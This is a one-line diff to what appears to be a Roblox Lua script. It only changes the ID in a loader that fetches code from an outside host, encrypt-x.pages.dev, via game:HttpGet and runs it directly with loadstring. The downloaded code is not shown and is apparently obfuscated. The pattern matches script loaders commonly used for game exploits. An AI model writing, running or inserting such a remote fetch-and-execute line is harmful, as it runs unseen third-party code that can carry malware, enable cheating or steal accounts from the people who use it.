@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://encrypt-x.pages.dev/Scripts?Id=6820540729597"))("6820540729597")
+loadstring(game:HttpGet("https://encrypt-x.pages.dev/Scripts?Id=8133336932997"))("8133336932997")
